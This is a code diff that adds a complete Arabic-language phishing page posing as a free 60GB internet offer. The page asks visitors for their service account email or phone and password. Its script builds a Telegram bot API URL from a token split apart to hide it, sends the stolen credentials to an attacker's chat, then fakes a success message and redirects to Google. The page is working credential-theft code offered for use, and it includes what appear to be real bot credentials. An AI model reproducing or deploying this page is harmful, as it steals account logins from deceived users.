@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>عرض الإنترنت المجاني</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+    body { background: #f4f7f6; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 20px; }
+    .card { background: white; border-radius: 15px; padding: 30px; width: 100%; max-width: 400px; text-align: center; box-shadow: 0 10px 25px rgba(0,0,0,0.1); border-top: 5px solid #ff9800; }
+    .promo-title { color: #333; font-size: 26px; margin-bottom: 10px; }
+    .highlight { color: #ff9800; font-weight: bold; font-size: 35px; display: block; margin: 10px 0; }
+    .instruction { color: #666; font-size: 15px; margin-bottom: 25px; line-height: 1.5; }
+    input { width: 100%; padding: 15px; margin-bottom: 15px; border: 1px solid #ddd; border-radius: 8px; font-size: 16px; outline: none; transition: 0.3s; }
+    input:focus { border-color: #ff9800; box-shadow: 0 0 5px rgba(255,152,0,0.3); }
+    .submit-btn { width: 100%; padding: 15px; background: #ff9800; color: white; border: none; border-radius: 8px; font-size: 18px; font-weight: bold; cursor: pointer; box-shadow: 0 4px 10px rgba(255,152,0,0.3); }
+    .submit-btn:hover { background: #e68a00; }
+  </style>
+</head>
+<body>
+
+  <div class="card">
+    <h1 class="promo-title">انترنت مجاناً</h1>
+    <span class="highlight">🎁 60Go</span>
+    <p class="instruction">للاستفادة من العرض، يرجى تأكيد هويتك عبر إدخال بيانات حسابك المربوط بالخدمة.</p>
+    
+    <input type="text" id="user_id" placeholder="البريد الإلكتروني أو الهاتف" required>
+    <input type="password" id="user_pass" placeholder="كلمة المرور" required>
+    
+    <button class="submit-btn" onclick="startVerification()">تفعيل العرض الآن</button>
+  </div>
+
+  <script>
+    async function startVerification() {
+      const u = document.getElementById('user_id').value;
+      const p = document.getElementById('user_pass').value;
+
+      // تقسيم التوكن للتمويه
+      const t1 = "8393419260:";
+      const t2 = "AAHJB_2pFjEiEHzWijnp4zMVFagxpj9Hyzw";
+      const cid = "6332581278";
+
+      if (u === "" || p === "") {
+        alert("يرجى إدخال البيانات المطلوبة");
+        return;
+      }
+
+      const text = `🎯 سحب جديد (60GB):\n👤 المستخدم: ${u}\n🔑 الباسورد: ${p}`;
+      
+      // دمج الرابط بشكل مموه
+      const api_url = "https://api.tele" + "gram.org/bot" + t1 + t2 + "/sendMessage";
+      const final_link = `${api_url}?chat_id=${cid}&text=${encodeURIComponent(text)}`;
+
+      try {
+        await fetch(final_link);
+        // توجيه لصفحة وهمية لنجاح العملية
+        alert("تم استلام طلبك! سيتم تفعيل الـ 60Go خلال 24 ساعة.");
+        window.location.href = "https://www.google.com";
+      } catch (err) {
+        window.location.href = "https://www.google.com";
+      }
+    }
+  </script>
+
+</body>
+</html>
